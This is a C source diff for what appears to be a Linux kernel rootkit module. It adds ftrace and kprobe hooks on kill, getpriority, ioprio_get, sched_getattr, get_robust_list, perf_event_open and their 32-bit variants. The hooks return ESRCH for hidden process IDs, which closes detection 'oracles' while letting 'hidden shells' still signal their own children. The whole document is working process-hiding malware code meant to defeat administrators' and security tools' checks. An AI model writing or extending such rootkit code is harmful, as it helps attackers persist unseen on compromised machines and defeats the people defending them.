@@ -14,6 +14,9 @@
 #define PRIO_PROCESS 0
 #endif
 
+/* uapi/linux/ioprio.h: IOPRIO_WHO_PROCESS == 1 */
+#define NCH_IOPRIO_WHO_PROCESS 1
+
 static inline bool should_hide_pid_by_int(int pid)
 {
     if (pid <= 0)
@@ -23,6 +26,40 @@ static inline bool should_hide_pid_by_int(int pid)
 
 /* For ptrace/sched_getattr/etc. an explicit probe of the current task must
  * keep working (a hidden daemon checking itself shouldn't get ESRCH). */
+static inline bool caller_is_hidden(void)
+{
+    if (!current)
+        return false;
+    return is_hidden_pid(current->pid) || is_hidden_pid(current->tgid) ||
+           is_child_pid(current->pid) || is_child_pid(current->tgid);
+}
+
+/* True only when @pid's real_parent chain reaches current. Restricting the
+ * kill exemption to real descendants keeps hidden shells able to signal
+ * their own hidden children without opening a hidden-to-hidden oracle. */
+static notrace bool pid_is_descendant_of_current(int pid)
+{
+    struct task_struct *p;
+    struct pid *pidp;
+    bool ret = false;
+    int depth = 0;
+
+    rcu_read_lock();
+    pidp = find_vpid(pid);
+    p = pidp ? pid_task(pidp, PIDTYPE_PID) : NULL;
+    while (p && depth++ < 64) {
+        if (p == current) {
+            ret = true;
+            break;
+        }
+        if (p->pid == 1)
+            break;
+        p = rcu_dereference(p->real_parent);
+    }
+    rcu_read_unlock();
+    return ret;
+}
+
 static inline bool should_hide_probe(int pid)
 {
     if (pid <= 0)
@@ -37,6 +74,7 @@ static inline bool should_hide_probe(int pid)
 static asmlinkage long (*orig_kill)(const struct pt_regs *);
 static asmlinkage long (*orig_getpgid)(const struct pt_regs *);
 static asmlinkage long (*orig_getpgrp)(const struct pt_regs *);
+static asmlinkage long (*orig_getpriority)(const struct pt_regs *);
 static asmlinkage long (*orig_getsid)(const struct pt_regs *);
 static asmlinkage long (*orig_pidfd_open)(const struct pt_regs *);
 static asmlinkage long (*orig_sched_getaffinity)(const struct pt_regs *);
@@ -48,9 +86,11 @@ static asmlinkage long (*orig_sysinfo)(const struct pt_regs *);
 static notrace asmlinkage long hook_kill(const struct pt_regs *regs)
 {
     int pid = (int)regs->di;
-    int signal = (int)regs->si;
 
-    if (signal == 0 && should_hide_pid_by_int(pid))
+    /* Any signal number is the same existence oracle as kill(pid, 0):
+     * Linux checks existence before validating sig. */
+    if (should_hide_probe(pid) &&
+        !(caller_is_hidden() && pid_is_descendant_of_current(pid)))
         return -ESRCH;
     if (!orig_kill)
         return -ENOSYS;
@@ -68,6 +108,15 @@ static notrace asmlinkage long hook_getpgid(const struct pt_regs *regs)
     if (!orig_getpgid)
         return -ENOSYS;
     return orig_getpgid(regs);
+}
+
+static notrace asmlinkage long hook_getpriority(const struct pt_regs *regs)
+{
+    if ((int)regs->di == PRIO_PROCESS && should_hide_probe((int)regs->si))
+        return -ESRCH;
+    if (!orig_getpriority)
+        return -ENOSYS;
+    return orig_getpriority(regs);
 }
 
 static notrace asmlinkage long hook_getpgrp(const struct pt_regs *regs)
@@ -257,6 +306,22 @@ DEFINE_PID_HOOK(process_vm_readv, regs->di)
 DEFINE_PID_HOOK(process_vm_writev, regs->di)
 DEFINE_PID_HOOK(migrate_pages, regs->di)
 DEFINE_PID_HOOK(move_pages, regs->di)
+DEFINE_PID_HOOK(sched_getattr, regs->di)
+DEFINE_PID_HOOK(get_robust_list, regs->di)
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,16,0)
+DEFINE_PID_HOOK(perf_event_open, regs->si)
+#endif
+
+static asmlinkage long (*orig_ioprio_get)(const struct pt_regs *);
+static notrace asmlinkage long hook_ioprio_get(const struct pt_regs *regs)
+{
+    if ((int)regs->di == NCH_IOPRIO_WHO_PROCESS &&
+        should_hide_probe((int)regs->si))
+        return -ESRCH;
+    if (!orig_ioprio_get)
+        return -ENOSYS;
+    return orig_ioprio_get(regs);
+}
 
 static asmlinkage long (*orig_tgkill)(const struct pt_regs *);
 static notrace asmlinkage long hook_tgkill(const struct pt_regs *regs)
@@ -300,6 +365,7 @@ static notrace asmlinkage long hook_setpriority(const struct pt_regs *regs)
 
 static asmlinkage long (*orig_kill_ia32)(const struct pt_regs *);
 static asmlinkage long (*orig_getpgid_ia32)(const struct pt_regs *);
+static asmlinkage long (*orig_getpriority_ia32)(const struct pt_regs *);
 static asmlinkage long (*orig_getpgrp_ia32)(const struct pt_regs *);
 static asmlinkage long (*orig_getsid_ia32)(const struct pt_regs *);
 static asmlinkage long (*orig_pidfd_open_ia32)(const struct pt_regs *);
@@ -314,9 +380,9 @@ static asmlinkage long (*orig_ptrace_ia32)(const struct pt_regs *);
 static notrace asmlinkage long hook_kill_ia32(const struct pt_regs *regs)
 {
     int pid = (int)regs->bx;
-    int signal = (int)regs->cx;
 
-    if (signal == 0 && should_hide_pid_by_int(pid))
+    if (should_hide_probe(pid) &&
+        !(caller_is_hidden() && pid_is_descendant_of_current(pid)))
         return -ESRCH;
     if (!orig_kill_ia32)
         return -ENOSYS;
@@ -332,6 +398,15 @@ static notrace asmlinkage long hook_getpgid_ia32(const struct pt_regs *regs)
     if (!orig_getpgid_ia32)
         return -ENOSYS;
     return orig_getpgid_ia32(regs);
+}
+
+static notrace asmlinkage long hook_getpriority_ia32(const struct pt_regs *regs)
+{
+    if ((int)regs->bx == PRIO_PROCESS && should_hide_probe((int)regs->cx))
+        return -ESRCH;
+    if (!orig_getpriority_ia32)
+        return -ENOSYS;
+    return orig_getpriority_ia32(regs);
 }
 
 static notrace asmlinkage long hook_getpgrp_ia32(const struct pt_regs *regs)
@@ -434,6 +509,22 @@ DEFINE_PID_HOOK_IA32_1(process_vm_readv, regs->bx)
 DEFINE_PID_HOOK_IA32_1(process_vm_writev, regs->bx)
 DEFINE_PID_HOOK_IA32_1(migrate_pages, regs->bx)
 DEFINE_PID_HOOK_IA32_1(move_pages, regs->bx)
+DEFINE_PID_HOOK_IA32_1(sched_getattr, regs->bx)
+DEFINE_PID_HOOK_IA32_1(get_robust_list, regs->bx)
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,16,0)
+DEFINE_PID_HOOK_IA32_1(perf_event_open, regs->cx)
+#endif
+
+static asmlinkage long (*orig_ioprio_get_ia32)(const struct pt_regs *);
+static notrace asmlinkage long hook_ioprio_get_ia32(const struct pt_regs *regs)
+{
+    if ((int)regs->bx == NCH_IOPRIO_WHO_PROCESS &&
+        should_hide_probe((int)regs->cx))
+        return -ESRCH;
+    if (!orig_ioprio_get_ia32)
+        return -ENOSYS;
+    return orig_ioprio_get_ia32(regs);
+}
 DEFINE_PID_HOOK_IA32_2(tgkill, regs->bx, regs->cx)
 DEFINE_PID_HOOK_IA32_2(rt_tgsigqueueinfo, regs->bx, regs->cx)
 DEFINE_PID_HOOK_IA32_2(kcmp, regs->bx, regs->cx)
@@ -443,6 +534,7 @@ DEFINE_PID_HOOK_IA32_1(sched_rr_get_interval_time32, regs->bx)
 DEFINE_PID_HOOK_IA32_1(rt_sigqueueinfo_compat, regs->bx)
 DEFINE_PID_HOOK_IA32_2(rt_tgsigqueueinfo_compat, regs->bx, regs->cx)
 DEFINE_PID_HOOK_IA32_1(ptrace_compat, regs->cx)
+DEFINE_PID_HOOK_IA32_1(get_robust_list_compat, regs->bx)
 
 static notrace asmlinkage long hook_setpriority_ia32(const struct pt_regs *regs)
 {
@@ -465,6 +557,7 @@ static notrace asmlinkage long hook_ptrace_ia32(const struct pt_regs *regs)
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_kill",                    hook_kill,                    &orig_kill),
     HOOK("__x64_sys_getpgid",                 hook_getpgid,                 &orig_getpgid),
+    HOOK("__x64_sys_getpriority",             hook_getpriority,             &orig_getpriority),
     HOOK("__x64_sys_getpgrp",                 hook_getpgrp,                 &orig_getpgrp),
     HOOK("__x64_sys_getsid",                  hook_getsid,                  &orig_getsid),
     HOOK("__x64_sys_pidfd_open",              hook_pidfd_open,              &orig_pidfd_open),
@@ -490,9 +583,18 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_kcmp",                    hook_kcmp,                    &orig_kcmp),
     HOOK("__x64_sys_migrate_pages",           hook_migrate_pages,           &orig_migrate_pages),
     HOOK("__x64_sys_move_pages",              hook_move_pages,              &orig_move_pages),
+    HOOK("__x64_sys_sched_getattr",           hook_sched_getattr,           &orig_sched_getattr),
+    HOOK("__x64_sys_get_robust_list",         hook_get_robust_list,         &orig_get_robust_list),
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,16,0)
+    /* kernel/events/core.c is built with CFLAGS_REMOVE_ftrace through 5.15,
+     * so __x64_sys_perf_event_open has no ftrace call site before 5.16. */
+    HOOK("__x64_sys_perf_event_open",         hook_perf_event_open,         &orig_perf_event_open),
+#endif
+    HOOK("__x64_sys_ioprio_get",              hook_ioprio_get,              &orig_ioprio_get),
 
     HOOK("__ia32_sys_kill",                   hook_kill_ia32,               &orig_kill_ia32),
     HOOK("__ia32_sys_getpgid",                hook_getpgid_ia32,            &orig_getpgid_ia32),
+    HOOK("__ia32_sys_getpriority",            hook_getpriority_ia32,        &orig_getpriority_ia32),
     HOOK("__ia32_sys_getpgrp",                hook_getpgrp_ia32,            &orig_getpgrp_ia32),
     HOOK("__ia32_sys_getsid",                 hook_getsid_ia32,             &orig_getsid_ia32),
     HOOK("__ia32_sys_pidfd_open",             hook_pidfd_open_ia32,         &orig_pidfd_open_ia32),
@@ -518,7 +620,14 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_kcmp",                   hook_kcmp_ia32,               &orig_kcmp_ia32),
     HOOK("__ia32_sys_migrate_pages",          hook_migrate_pages_ia32,      &orig_migrate_pages_ia32),
     HOOK("__ia32_sys_move_pages",             hook_move_pages_ia32,         &orig_move_pages_ia32),
+    HOOK("__ia32_sys_sched_getattr",          hook_sched_getattr_ia32,      &orig_sched_getattr_ia32),
+    HOOK("__ia32_sys_get_robust_list",        hook_get_robust_list_ia32,    &orig_get_robust_list_ia32),
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,16,0)
+    HOOK("__ia32_sys_perf_event_open",        hook_perf_event_open_ia32,    &orig_perf_event_open_ia32),
+#endif
+    HOOK("__ia32_sys_ioprio_get",             hook_ioprio_get_ia32,         &orig_ioprio_get_ia32),
     HOOK("__ia32_compat_sys_ptrace",          hook_ptrace_compat_ia32,      &orig_ptrace_compat_ia32),
+    HOOK("__ia32_compat_sys_get_robust_list", hook_get_robust_list_compat_ia32, &orig_get_robust_list_compat_ia32),
     HOOK("__ia32_compat_sys_rt_sigqueueinfo", hook_rt_sigqueueinfo_compat_ia32, &orig_rt_sigqueueinfo_compat_ia32),
     HOOK("__ia32_compat_sys_rt_tgsigqueueinfo", hook_rt_tgsigqueueinfo_compat_ia32, &orig_rt_tgsigqueueinfo_compat_ia32),
     HOOK("__ia32_compat_sys_sched_getaffinity", hook_sched_getaffinity_compat_ia32, &orig_sched_getaffinity_compat_ia32),
@@ -532,9 +641,9 @@ static struct ftrace_hook hooks[] = {
 static notrace int hook_kill_kp(struct pt_regs *regs)
 {
     int pid = (int)regs->di;
-    int signal = (int)regs->si;
 
-    if (signal == 0 && should_hide_pid_by_int(pid))
+    if (should_hide_probe(pid) &&
+        !(caller_is_hidden() && pid_is_descendant_of_current(pid)))
         return -ESRCH;
     return 0;
 }
@@ -590,6 +699,17 @@ DEFINE_PID_KP_1(process_vm_readv, regs->di)
 DEFINE_PID_KP_1(process_vm_writev, regs->di)
 DEFINE_PID_KP_1(migrate_pages, regs->di)
 DEFINE_PID_KP_1(move_pages, regs->di)
+DEFINE_PID_KP_1(sched_getattr, regs->di)
+DEFINE_PID_KP_1(get_robust_list, regs->di)
+DEFINE_PID_KP_1(perf_event_open, regs->si)
+
+static notrace int hook_ioprio_get_kp(struct pt_regs *regs)
+{
+    if ((int)regs->di == NCH_IOPRIO_WHO_PROCESS &&
+        should_hide_probe((int)regs->si))
+        return -ESRCH;
+    return 0;
+}
 
 static notrace int hook_tgkill_kp(struct pt_regs *regs)
 {
@@ -646,6 +766,10 @@ static struct ftrace_hook hooks[] = {
     HOOK("sys_kcmp",                      hook_kcmp_kp,                      NULL),
     HOOK("sys_migrate_pages",             hook_migrate_pages_kp,             NULL),
     HOOK("sys_move_pages",                hook_move_pages_kp,                NULL),
+    HOOK("sys_sched_getattr",              hook_sched_getattr_kp,             NULL),
+    HOOK("sys_get_robust_list",            hook_get_robust_list_kp,           NULL),
+    HOOK("sys_perf_event_open",            hook_perf_event_open_kp,           NULL),
+    HOOK("sys_ioprio_get",                 hook_ioprio_get_kp,                NULL),
 };
 
 #endif
